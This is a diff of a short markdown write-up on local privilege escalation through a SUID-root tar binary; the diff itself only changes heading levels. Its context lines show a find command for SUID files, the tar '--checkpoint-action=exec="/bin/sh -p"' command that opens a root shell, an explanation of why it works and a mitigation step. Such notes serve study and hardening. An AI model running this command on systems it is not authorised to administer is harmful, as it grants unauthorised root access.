@@ -1,6 +1,6 @@
 # SUID PrivEsc: tar
 
-## 1. Discovery
+# 1. Discovery
 **Command used to find the SUID bit:**
 ```bash
 find / -perm -4000 2>/dev/null | grep tar
@@ -12,7 +12,7 @@ Expected output:
 /bin/tar
 ```
 
-## 2. Exploitation
+# 2. Exploitation
 the exploit/abuse command:
 
 ```bash
@@ -33,7 +33,7 @@ root
 rootshell#
 ```
 
-## 3. Why it works
+# 3. Why it works
 Breaking down the command: tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec="/bin/sh -p"
 
 + tar -> Runs the archiving utility with SUID root privileges (EUID=0).
@@ -44,7 +44,7 @@ Breaking down the command: tar -cf /dev/null /dev/null --checkpoint=1 --checkpoi
 
 + --checkpoint-action=exec="..." -> Tells tar to execute an arbitrary command at the checkpoint. Because tar is SUID root, /bin/sh -p spawns as root with privileges preserved.
 
-## 4. Mitigation (How to fix it)
+# 4. Mitigation (How to fix it)
 Remove the SUID bit:
 
 ```bash
